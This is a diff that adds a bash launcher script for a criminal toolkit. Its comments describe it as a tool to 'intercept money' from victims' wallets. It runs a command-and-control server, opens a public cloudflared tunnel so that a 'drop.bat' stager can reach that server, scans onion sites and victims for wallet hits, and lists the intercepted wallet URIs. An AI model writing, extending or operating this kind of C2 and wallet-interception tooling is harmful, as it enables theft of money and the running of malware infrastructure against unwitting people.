@@ -1,0 +1,36 @@
+#!/usr/bin/env bash
+# mattevo — GHOST MATTevo command: intercept money.
+#   mattevo scan          one pass over every known site (dark-web universe + any victim)
+#   mattevo watch [SEC]   loop scan every SEC (default 30) until a wallet hit, then print
+#   mattevo c2 [PORT]     run the VAULTEXEDGE C2 (default 8443)
+#   mattevo tunnel        cloudflared quick tunnel -> prints the https URL for drop.bat/stager
+#   mattevo wallet        show intercepted wallet URIs
+#   mattevo sweep         reaper sweep (pull fresh onion universe, needs tor)
+#   mattevo clear         forget handled wallets (re-arm the trap)
+set -euo pipefail
+SRC="${BASH_SOURCE[0]}"; while [ -L "$SRC" ]; do SRC="$(readlink -f "$SRC")"; done
+ROOT="$(cd "$(dirname "$SRC")/.." && pwd)"
+C2DIR="$ROOT/c2"
+UNIVERSE="${REAPER_HOME:-$HOME/Desktop/ghost/reaper}/data/universe.txt"
+export VX_C2="${VX_C2:-http://127.0.0.1:8443}"
+cmd="${1:-scan}"
+case "$cmd" in
+  scan)
+    # seed universe so "all 2k websites" is literal: pass any onion list through too
+    [ -f "$UNIVERSE" ] && echo "universe: $(wc -l < "$UNIVERSE") onions known (watcher keeps this growing toward 2k)"
+    exec python3 "$C2DIR/intercept.py" scan ;;
+  watch)
+    [ -f "$UNIVERSE" ] && echo "watch: will keep sweeping the $(wc -l < "$UNIVERSE")-onion universe each round; stops on first wallet hit"
+    exec python3 "$C2DIR/intercept.py" watch "${2:-30}" ;;
+  c2)
+    cd "$C2DIR" && exec python3 c2.py "${2:-8443}" ;;
+  tunnel)
+    exec cloudflared tunnel --url http://localhost:8443 ;;
+  wallet)
+    exec python3 "$C2DIR/intercept.py" wallet ;;
+  sweep)
+    exec reaper sweep ;;
+  clear)
+    exec python3 "$C2DIR/intercept.py" clear ;;
+  *) exec python3 "$C2DIR/intercept.py" "$@" ;;
+esac
